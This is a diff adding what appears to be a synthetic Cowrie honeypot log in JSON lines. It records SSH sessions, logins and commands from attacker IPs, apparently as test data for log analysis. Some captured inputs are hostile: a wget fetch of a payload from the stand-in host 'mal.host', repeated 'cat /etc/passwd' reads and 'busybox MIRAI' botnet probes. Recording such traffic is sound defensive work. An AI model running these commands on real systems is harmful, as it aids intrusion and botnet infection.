@@ -1,0 +1,70 @@
+{"timestamp": "2026-03-12T08:00:00", "src_ip": "203.0.113.55", "eventid": "cowrie.command.input", "username": "root", "input": "wget hxxp://mal.host/x"}
+{"timestamp": "2026-03-12T08:06:00", "src_ip": "198.51.100.4", "eventid": "cowrie.login.success", "username": "ubnt"}
+{"timestamp": "2026-03-12T08:12:00", "src_ip": "203.0.113.55", "eventid": "cowrie.client.fingerprint", "username": "root"}
+{"timestamp": "2026-03-12T08:18:00", "src_ip": "203.0.113.55", "eventid": "cowrie.session.connect", "username": "pi"}
+{"timestamp": "2026-03-12T08:24:00", "src_ip": "203.0.113.55", "eventid": "cowrie.command.input", "username": "ubnt", "input": "uname -a"}
+{"timestamp": "2026-03-12T08:30:00", "src_ip": "203.0.113.55", "eventid": "cowrie.login.success", "username": "root"}
+{"timestamp": "2026-03-12T08:36:00", "src_ip": "10.12.45.88", "eventid": "cowrie.login.success", "username": "root"}
+{"timestamp": "2026-03-12T08:42:00", "src_ip": "198.51.100.4", "eventid": "cowrie.command.input", "username": "root", "input": "whoami"}
+{"timestamp": "2026-03-12T08:48:00", "src_ip": "198.51.100.4", "eventid": "cowrie.client.fingerprint", "username": "pi"}
+{"timestamp": "2026-03-12T08:54:00", "src_ip": "203.0.113.55", "eventid": "cowrie.client.fingerprint", "username": "ubnt"}
+{"timestamp": "2026-03-12T09:00:00", "src_ip": "203.0.113.55", "eventid": "cowrie.login.success", "username": "root"}
+{"timestamp": "2026-03-12T09:06:00", "src_ip": "10.12.45.88", "eventid": "cowrie.login.success", "username": "ubnt"}
+{"timestamp": "2026-03-12T09:12:00", "src_ip": "203.0.113.55", "eventid": "cowrie.command.input", "username": "root", "input": "ls"}
+{"timestamp": "2026-03-12T09:18:00", "src_ip": "203.0.113.55", "eventid": "cowrie.session.connect", "username": "ubnt"}
+{"timestamp": "2026-03-12T09:24:00", "src_ip": "198.51.100.4", "eventid": "cowrie.login.success", "username": "admin"}
+{"timestamp": "2026-03-12T09:30:00", "src_ip": "10.12.45.88", "eventid": "cowrie.session.connect", "username": "ubnt"}
+{"timestamp": "2026-03-12T09:36:00", "src_ip": "10.12.45.88", "eventid": "cowrie.session.connect", "username": "root"}
+{"timestamp": "2026-03-12T09:42:00", "src_ip": "10.12.45.88", "eventid": "cowrie.login.success", "username": "pi"}
+{"timestamp": "2026-03-12T09:48:00", "src_ip": "198.51.100.4", "eventid": "cowrie.command.input", "username": "root", "input": "cat /etc/passwd"}
+{"timestamp": "2026-03-12T09:54:00", "src_ip": "203.0.113.55", "eventid": "cowrie.command.input", "username": "root", "input": "whoami"}
+{"timestamp": "2026-03-12T10:00:00", "src_ip": "10.12.45.88", "eventid": "cowrie.command.input", "username": "pi", "input": "busybox MIRAI"}
+{"timestamp": "2026-03-12T10:06:00", "src_ip": "10.12.45.88", "eventid": "cowrie.command.input", "username": "pi", "input": "uname -a"}
+{"timestamp": "2026-03-12T10:12:00", "src_ip": "10.12.45.88", "eventid": "cowrie.command.input", "username": "admin", "input": "uname -a"}
+{"timestamp": "2026-03-12T10:18:00", "src_ip": "198.51.100.4", "eventid": "cowrie.session.connect", "username": "ubnt"}
+{"timestamp": "2026-03-12T10:24:00", "src_ip": "203.0.113.55", "eventid": "cowrie.login.success", "username": "admin"}
+{"timestamp": "2026-03-12T10:30:00", "src_ip": "198.51.100.4", "eventid": "cowrie.login.success", "username": "admin"}
+{"timestamp": "2026-03-12T10:36:00", "src_ip": "198.51.100.4", "eventid": "cowrie.session.connect", "username": "admin"}
+{"timestamp": "2026-03-12T10:42:00", "src_ip": "203.0.113.55", "eventid": "cowrie.command.input", "username": "pi", "input": "cat /etc/passwd"}
+{"timestamp": "2026-03-12T10:48:00", "src_ip": "198.51.100.4", "eventid": "cowrie.login.success", "username": "root"}
+{"timestamp": "2026-03-12T10:54:00", "src_ip": "198.51.100.4", "eventid": "cowrie.session.connect", "username": "root"}
+{"timestamp": "2026-03-12T11:00:00", "src_ip": "198.51.100.4", "eventid": "cowrie.session.connect", "username": "admin"}
+{"timestamp": "2026-03-12T11:06:00", "src_ip": "203.0.113.55", "eventid": "cowrie.client.fingerprint", "username": "admin"}
+{"timestamp": "2026-03-12T11:12:00", "src_ip": "203.0.113.55", "eventid": "cowrie.client.fingerprint", "username": "root"}
+{"timestamp": "2026-03-12T11:18:00", "src_ip": "198.51.100.4", "eventid": "cowrie.command.input", "username": "ubnt", "input": "cat /etc/passwd"}
+{"timestamp": "2026-03-12T11:24:00", "src_ip": "203.0.113.55", "eventid": "cowrie.command.input", "username": "pi", "input": "whoami"}
+{"timestamp": "2026-03-12T11:30:00", "src_ip": "10.12.45.88", "eventid": "cowrie.session.connect", "username": "pi"}
+{"timestamp": "2026-03-12T11:36:00", "src_ip": "198.51.100.4", "eventid": "cowrie.session.connect", "username": "admin"}
+{"timestamp": "2026-03-12T11:42:00", "src_ip": "198.51.100.4", "eventid": "cowrie.login.success", "username": "ubnt"}
+{"timestamp": "2026-03-12T11:48:00", "src_ip": "198.51.100.4", "eventid": "cowrie.command.input", "username": "root", "input": "cat /etc/passwd"}
+{"timestamp": "2026-03-12T11:54:00", "src_ip": "10.12.45.88", "eventid": "cowrie.command.input", "username": "pi", "input": "whoami"}
+{"timestamp": "2026-03-12T12:00:00", "src_ip": "203.0.113.55", "eventid": "cowrie.command.input", "username": "root", "input": "busybox MIRAI"}
+{"timestamp": "2026-03-12T12:06:00", "src_ip": "198.51.100.4", "eventid": "cowrie.command.input", "username": "pi", "input": "cat /etc/passwd"}
+{"timestamp": "2026-03-12T12:12:00", "src_ip": "203.0.113.55", "eventid": "cowrie.login.success", "username": "ubnt"}
+{"timestamp": "2026-03-12T12:18:00", "src_ip": "198.51.100.4", "eventid": "cowrie.command.input", "username": "pi", "input": "uname -a"}
+{"timestamp": "2026-03-12T12:24:00", "src_ip": "10.12.45.88", "eventid": "cowrie.session.connect", "username": "pi"}
+{"timestamp": "2026-03-12T12:30:00", "src_ip": "198.51.100.4", "eventid": "cowrie.client.fingerprint", "username": "ubnt"}
+{"timestamp": "2026-03-12T12:36:00", "src_ip": "203.0.113.55", "eventid": "cowrie.client.fingerprint", "username": "root"}
+{"timestamp": "2026-03-12T12:42:00", "src_ip": "198.51.100.4", "eventid": "cowrie.login.success", "username": "pi"}
+{"timestamp": "2026-03-12T12:48:00", "src_ip": "203.0.113.55", "eventid": "cowrie.login.success", "username": "pi"}
+{"timestamp": "2026-03-12T12:54:00", "src_ip": "203.0.113.55", "eventid": "cowrie.client.fingerprint", "username": "root"}
+{"timestamp": "2026-03-12T13:00:00", "src_ip": "10.12.45.88", "eventid": "cowrie.command.input", "username": "pi", "input": "ls"}
+{"timestamp": "2026-03-12T13:06:00", "src_ip": "198.51.100.4", "eventid": "cowrie.login.success", "username": "admin"}
+{"timestamp": "2026-03-12T13:12:00", "src_ip": "203.0.113.55", "eventid": "cowrie.client.fingerprint", "username": "pi"}
+{"timestamp": "2026-03-12T13:18:00", "src_ip": "203.0.113.55", "eventid": "cowrie.login.success", "username": "root"}
+{"timestamp": "2026-03-12T13:24:00", "src_ip": "10.12.45.88", "eventid": "cowrie.client.fingerprint", "username": "pi"}
+{"timestamp": "2026-03-12T13:30:00", "src_ip": "10.12.45.88", "eventid": "cowrie.client.fingerprint", "username": "ubnt"}
+{"timestamp": "2026-03-12T13:36:00", "src_ip": "203.0.113.55", "eventid": "cowrie.session.connect", "username": "admin"}
+{"timestamp": "2026-03-12T13:42:00", "src_ip": "198.51.100.4", "eventid": "cowrie.client.fingerprint", "username": "ubnt"}
+{"timestamp": "2026-03-12T13:48:00", "src_ip": "10.12.45.88", "eventid": "cowrie.client.fingerprint", "username": "pi"}
+{"timestamp": "2026-03-12T13:54:00", "src_ip": "203.0.113.55", "eventid": "cowrie.session.connect", "username": "pi"}
+{"timestamp": "2026-03-12T14:00:00", "src_ip": "10.12.45.88", "eventid": "cowrie.command.input", "username": "admin", "input": "busybox MIRAI"}
+{"timestamp": "2026-03-12T14:06:00", "src_ip": "10.12.45.88", "eventid": "cowrie.session.connect", "username": "pi"}
+{"timestamp": "2026-03-12T14:12:00", "src_ip": "198.51.100.4", "eventid": "cowrie.session.connect", "username": "pi"}
+{"timestamp": "2026-03-12T14:18:00", "src_ip": "10.12.45.88", "eventid": "cowrie.session.connect", "username": "pi"}
+{"timestamp": "2026-03-12T14:24:00", "src_ip": "198.51.100.4", "eventid": "cowrie.session.connect", "username": "root"}
+{"timestamp": "2026-03-12T14:30:00", "src_ip": "10.12.45.88", "eventid": "cowrie.command.input", "username": "root", "input": "pwd"}
+{"timestamp": "2026-03-12T14:36:00", "src_ip": "203.0.113.55", "eventid": "cowrie.command.input", "username": "root", "input": "wget hxxp://mal.host/x"}
+{"timestamp": "2026-03-12T14:42:00", "src_ip": "10.12.45.88", "eventid": "cowrie.command.input", "username": "root", "input": "cat /etc/passwd"}
+{"timestamp": "2026-03-12T14:48:00", "src_ip": "198.51.100.4", "eventid": "cowrie.session.connect", "username": "pi"}
+{"timestamp": "2026-03-12T14:54:00", "src_ip": "203.0.113.55", "eventid": "cowrie.client.fingerprint", "username": "pi"}
